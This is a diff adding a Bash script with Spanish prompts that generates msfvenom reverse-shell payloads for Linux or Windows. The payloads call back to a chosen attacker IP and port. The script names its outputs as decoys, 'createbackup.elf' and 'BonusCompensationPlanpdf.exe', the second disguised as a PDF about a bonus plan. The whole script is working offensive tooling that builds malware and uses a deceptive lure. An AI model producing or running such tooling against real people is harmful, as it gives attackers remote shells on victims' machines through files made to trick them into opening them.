@@ -1,0 +1,56 @@
+#!/usr/bin/env bash
+
+KALI_IP="${1-}"
+
+if [ -z "$KALI_IP" ]; then
+    # Obtener IPs disponibles y filtrar vacíos
+    mapfile -t IPS < <(hostname -I | tr ' ' '\n' | grep -v '^$')
+
+    echo "--- IPs Disponibles ---"
+    for i in "${!IPS[@]}"; do
+        echo "$((i+1)). ${IPS[$i]}"
+    done
+
+    # Selección de IP
+    read -p "Selecciona el número de la IP: " IP_CHOICE
+    KALI_IP=${IPS[$((IP_CHOICE-1))]}
+
+    if [ -z "$KALI_IP" ]; then
+        echo "Selección inválida."
+        exit 1
+    fi
+fi
+
+echo "IP seleccionada: $KALI_IP"
+echo "-----------------------"
+
+# Selección de puerto (default 443)
+read -p "Puerto a usar [443] (Enter para default): " LPORT
+LPORT="${LPORT:-443}"
+if ! [[ "$LPORT" =~ ^[0-9]+$ ]] || (( LPORT < 1 || LPORT > 65535 )); then
+    echo "Puerto inválido: $LPORT (debe ser un número entre 1 y 65535)."
+    exit 1
+fi
+
+# Selección de OS
+echo "Elige el sistema operativo target:"
+echo "1. Linux (x64)"
+echo "2. Windows"
+read -p "Selección [1-2]: " OS_CHOICE
+
+case $OS_CHOICE in
+    1)
+        echo "Generando payload Linux..."
+        msfvenom -p linux/x64/shell_reverse_tcp LHOST="$KALI_IP" LPORT="$LPORT" -f elf > createbackup.elf
+        echo "Archivo creado: createbackup.elf"
+        ;;
+    2)
+        echo "Generando payload Windows..."
+        msfvenom -p windows/shell_reverse_tcp LHOST="$KALI_IP" LPORT="$LPORT" -f exe > BonusCompensationPlanpdf.exe
+        echo "Archivo creado: BonusCompensationPlanpdf.exe"
+        ;;
+    *)
+        echo "Opción no válida."
+        exit 1
+        ;;
+esac
